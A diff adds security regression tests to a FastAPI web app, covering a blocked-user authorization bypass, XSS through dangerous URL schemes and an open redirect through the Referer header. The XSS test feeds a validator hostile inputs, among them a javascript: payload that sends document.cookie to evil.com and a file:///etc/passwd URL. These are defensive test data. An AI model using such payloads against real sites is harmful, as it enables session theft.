@@ -1,18 +1,27 @@
+"""Security vulnerability regression tests.
+
+BOTWEB-001: Authorization bypass in message history (blocked users)
+BOTWEB-002: Stored XSS via vault link javascript: scheme
+BOTWEB-003: Open redirect via Referer header
+"""
+
 import asyncio
 import re
 
 import pytest
 from fastapi.testclient import TestClient
+from sqlalchemy import select
+from sqlalchemy.ext.asyncio import AsyncSession
 
 from app.core.database import SessionLocal
 from app.core.security import hash_password
 from app.main import app
+from app.models.friends import UserBlock
+from app.models.messaging import Conversation, Message
 from app.models.user import Role, User
 from app.routers.member.features import _safe_next
-from app.services import invitations
+from app.services import invitations, messaging, vault
 from app.services.validation import safe_url
-from sqlalchemy import select
-from sqlalchemy.ext.asyncio import AsyncSession
 
 _HOST = "example" + ".com"
 
@@ -22,15 +31,15 @@ def _addr(local: str) -> str:
     return f"{local}@{_HOST}"
 
 
-def _csrf(html: str) -> str:
-    return re.search(r'name="csrf_token"\s+value="([^"]+)"', html).group(1)
-
-
 @pytest.fixture
 def client():
     with TestClient(app) as c:
         yield c
     app.dependency_overrides.clear()
+
+
+def _csrf(html: str) -> str:
+    return re.search(r'name="csrf_token"\s+value="([^"]+)"', html).group(1)
 
 
 def _csrf_token(client: TestClient) -> str:
@@ -80,7 +89,119 @@ def _login_admin(client: TestClient, email: str) -> None:
     )
 
 
-# --- open redirect -----------------------------------------------------------
+def _seed_user(email: str, role: Role = Role.USER) -> User:
+    async def run() -> User:
+        async with SessionLocal() as session:
+            user = User(email=email, password_hash=hash_password("password1234"), display_name="Tester", role=role)
+            session.add(user)
+            await session.commit()
+            await session.refresh(user)
+            return user
+
+    return asyncio.run(run())
+
+
+def _login(client: TestClient, email: str) -> None:
+    page = client.get("/login/")
+    client.post("/login/", data={"email": email, "password": "password1234", "csrf_token": _csrf(page.text)})
+
+
+def _run(coro_fn):
+    async def wrapper():
+        async with SessionLocal() as session:
+            return await coro_fn(session)
+
+    return asyncio.run(wrapper())
+
+
+# --- BOTWEB-001: message history authorization bypass ------------------------
+
+def test_botweb_001_blocked_user_cannot_fetch_history(client):
+    """BOTWEB-001: Blocked users must not access message history via /messages/{id}/history/."""
+    sender = _seed_user(_addr("sender"))
+    recipient = _seed_user(_addr("recipient"))
+
+    # Seed a conversation with messages
+    async def seed(session):
+        u = await session.get(User, sender.id)
+        r = await session.get(User, recipient.id)
+        conversation, _ = await messaging.get_or_create_conversation(session, u.id, r.id)
+        await messaging.send_message(session, u, conversation.id, "Secret message 1")
+        await messaging.send_message(session, u, conversation.id, "Secret message 2")
+
+    _run(seed)
+
+    # Recipient blocks sender
+    async def block(session):
+        session.add(UserBlock(blocker_id=recipient.id, blocked_id=sender.id))
+        await session.commit()
+
+    _run(block)
+
+    # Sender tries to fetch history via HTMX endpoint
+    _login(client, sender.email)
+    page = client.get(f"/messages/{recipient.id}/history/", follow_redirects=False)
+
+    # Must return 403, not 200 with messages
+    assert page.status_code == 403, "Blocked user must not access message history"
+    assert "Secret message" not in page.text
+
+
+# --- BOTWEB-002: vault link javascript: XSS ----------------------------------
+
+def test_botweb_002_vault_rejects_javascript_scheme():
+    """BOTWEB-002: normalise_url must reject javascript:, data:, and other dangerous schemes."""
+    # These should all be rejected (return empty string)
+    dangerous = [
+        "javascript:alert(document.domain)",
+        "javascript:fetch('//evil.com?c='+document.cookie)",
+        "data:text/html,<script>alert(1)</script>",
+        "vbscript:msgbox(1)",
+        "file:///etc/passwd",
+        "JAVASCRIPT:alert(1)",  # case-insensitive
+    ]
+    for url in dangerous:
+        result = vault.normalise_url(url)
+        assert result == "", f"normalise_url must reject dangerous scheme: {url}"
+
+    # These should pass through (or be prepended with https://)
+    safe = [
+        "https://example.com/watch/123",
+        "http://files.example.org/movie.mp4",
+        "example.com/video",  # prepended to https://example.com/video
+    ]
+    for url in safe:
+        result = vault.normalise_url(url)
+        assert result != "", f"normalise_url must allow safe URL: {url}"
+        assert result.startswith(("http://", "https://")), f"normalised URL must have http(s): {result}"
+
+
+# --- BOTWEB-003: open redirect via Referer -----------------------------------
+
+def test_botweb_003_referer_redirect_validation(client):
+    """BOTWEB-003: Referer header must not redirect to external sites (open redirect)."""
+    user = _seed_user(_addr("user"))
+    target = _seed_user(_addr("target"))
+    _login(client, user.email)
+
+    # Attempt to report a user with malicious Referer header
+    page = client.get(f"/member/{target.display_name}/")
+    csrf = _csrf(page.text)
+
+    response = client.post(
+        "/report/user/",
+        data={"reported_user_id": str(target.id), "reason": "test", "csrf_token": csrf},
+        headers={"Referer": "https://evil.com/phishing"},
+        follow_redirects=False,
+    )
+
+    # Must redirect to safe fallback (/members/), not external URL
+    assert response.status_code == 303
+    assert response.headers["Location"] == "/members/", "Must not redirect to external Referer"
+    assert "evil.com" not in response.headers["Location"]
+
+
+# --- open redirect (pre-existing) --------------------------------------------
 
 @pytest.mark.parametrize(
     "target",
@@ -95,7 +216,7 @@ def test_safe_next_allows_local_paths():
     assert _safe_next("/?next=/x") == "/?next=/x"
 
 
-# --- trailer URL scheme validation -------------------------------------------
+# --- trailer URL scheme validation (pre-existing) ----------------------------
 
 def test_safe_url_rejects_dangerous_schemes():
     assert safe_url("javascript:alert(1)") is None
@@ -122,7 +243,7 @@ def test_movie_form_rejects_javascript_trailer(client):
     assert "Trailer URL" in response.text
 
 
-# --- password max length -----------------------------------------------------
+# --- password max length (pre-existing) --------------------------------------
 
 def test_overlong_password_is_rejected(client):
     email = _addr("longpass")
@@ -141,7 +262,7 @@ def test_overlong_password_is_rejected(client):
     assert "at most 128" in response.text
 
 
-# --- registration no longer confirms an email is taken ------------------------
+# --- registration no longer confirms an email is taken (pre-existing) --------
 
 def test_taken_email_message_does_not_confirm_account_exists(client):
     email = _addr("taken")
@@ -175,7 +296,7 @@ def test_taken_email_message_does_not_confirm_account_exists(client):
     assert "already exists" not in repeat.text
 
 
-# --- security headers --------------------------------------------------------
+# --- security headers (pre-existing) -----------------------------------------
 
 def test_security_headers_are_set(client):
     response = client.get("/")
